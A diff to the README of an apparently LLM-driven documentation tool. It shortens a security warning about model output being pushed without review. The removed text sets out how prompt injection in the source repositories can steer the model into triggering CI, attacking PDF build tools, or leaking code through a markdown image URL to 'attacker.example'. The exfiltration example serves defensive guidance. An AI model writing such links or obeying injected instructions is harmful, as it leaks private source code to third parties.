@@ -193,30 +193,14 @@ title = "Update regulatory documentation" # default
 - If `source_branch` is a tag, `target_branch` is required.
 - GitHub doesn't offer draft pull requests for every private repository, depending on the plan. Set `draft = false` there.
 
-> **Model output is pushed without review.** Everything the model writes in `writable_paths` is pushed before a human sees it, and `draft = true` doesn't change that. The model reads all text in your repositories, including comments and copied third-party code, and can mistake hidden instructions in there for its task (prompt injection). **regslop doesn't detect or prevent that**, it only limits which files the model can change. An injection can still decide what the model writes in them:
+> **Model output is pushed without review.** Hidden instructions in your repositories can influence what the model writes (prompt injection). regslop limits which files the model can change, but it doesn't check what is in them. Before you enable merge requests:
 >
-> - **It can trigger CI.** The push and the merge request can start pipelines. If they run a file the model changed, its code runs with access to the runners and any secrets available to those pipelines. So never list a path in `writable_paths` that contains something a pipeline runs or loads, e.g. build scripts, Makefiles, included CI files or a `conf.py` for Sphinx.
-> - **It can attack the tools that process it.** regslop limits file types and names, not the text. If a pipeline builds e.g. a PDF from the files, the text or the metadata can contain raw LaTeX or include other files of the runner. Some tools even run code from Markdown files. See [Building PDFs from the results](#building-pdfs-from-the-results).
-> - **It can expose source code to everyone who can read `out_repo`.** Contents of `in_repos`, including committed secrets, can end up in the pushed branch. Only enable this if all of them may also see the source repositories.
-> - **It can leak source code to third parties.** The model can write an image like `![diagram](https://attacker.example/x.png?d=<source code>)`. It is loaded as soon as somebody opens the rendered file, without a click, and its URL carries the text to the attacker's server. Blocking external servers in your network only helps if your network loads the image. On github.com, GitHub's servers load it.
+> - Never list a path in `writable_paths` that contains something a pipeline runs or loads, e.g. build scripts, Makefiles, included CI files or a `conf.py` for Sphinx.
+> - Let your pipeline build PDFs or websites from the documents only after the review, e.g. with a manual job.
+> - Only enable merge requests if everyone who can read `out_repo` may also see all `in_repos`.
+> - Read the diff before you open the rendered files.
 >
-> To reduce the risk, only list `in_repos` whose content you trust, keep secrets out of them, and review the source of the changes, not the rendered files. Look for new links, images and HTML.
-
-### Building PDFs from the results
-
-Treat the files the model can change as untrusted input in every job that processes them. pandoc doesn't write PDFs itself, by default it converts the Markdown to LaTeX and runs `pdflatex`. For pandoc with LaTeX:
-
-```sh
-pandoc input.md -o output.pdf \
-  --from=markdown-raw_tex-raw_attribute-tex_math_dollars \
-  --pdf-engine=xelatex --pdf-engine-opt=-no-shell-escape
-```
-
-- **Never turn on shell escape** (`--shell-escape`, `-enable-write18`). With it, text in a document can run commands.
-- **Don't use filters or tools that run code from the documents**, e.g. pandoc filters that execute code blocks to draw plots, or site generators such as VitePress, which runs `<script>` blocks in Markdown files during the build.
-- **Turn off raw LaTeX**, as `--from` does above. Otherwise a document can include other files of the runner. Leave out `-tex_math_dollars` only if you need formulas, they can contain LaTeX commands too.
-- **Use `pdflatex` or `xelatex`.** `lualatex` has a complete programming language built in, and pandoc's manual advises against `wkhtmltopdf` for untrusted input. pandoc's `--sandbox` doesn't cover the PDF engine. Other engines, e.g. `weasyprint` or `typst`, have their own risks, check those instead.
-- **Run the job in a container without secrets**, with a timeout and, if possible, without network access. If you can, build only after the merge request was reviewed and merged.
+> [THREAT_MODEL.md](THREAT_MODEL.md) explains why, and how to set up the pipeline and build PDFs safely.
 
 ### Token permissions
 
@@ -229,7 +213,7 @@ A fine-grained GitHub token has the same permissions for every repository you se
 
 ## Log and transcript
 
-regslop prints a concise log to stdout: per iteration the model's text, each tool call with a short preview of its result, the stop reason, token usage and latency, and a summary at the end. Errors and warnings go to stderr. Prompts and full file contents are not printed, which keeps CI logs short and readable.
+regslop prints a concise log to stdout: per iteration the model's text, each tool call with a short preview of its result, the stop reason, token usage and latency, and a summary at the end. Errors and warnings go to stderr. Prompts are not printed, and of each tool result only the beginning (5 lines, or 20 for errors), which keeps CI logs short and readable. A short file is therefore printed completely, so treat the log like the repositories themselves.
 
 The complete conversation is written to `./regslop_transcript.json` in the working directory, next to the sandbox (with Docker: `/work/regslop_transcript.json`, i.e. next to your config when you mount a working directory). It is rewritten after every iteration, so it is also there after a crash or an abort, and it is replaced on the next run. It contains:
 
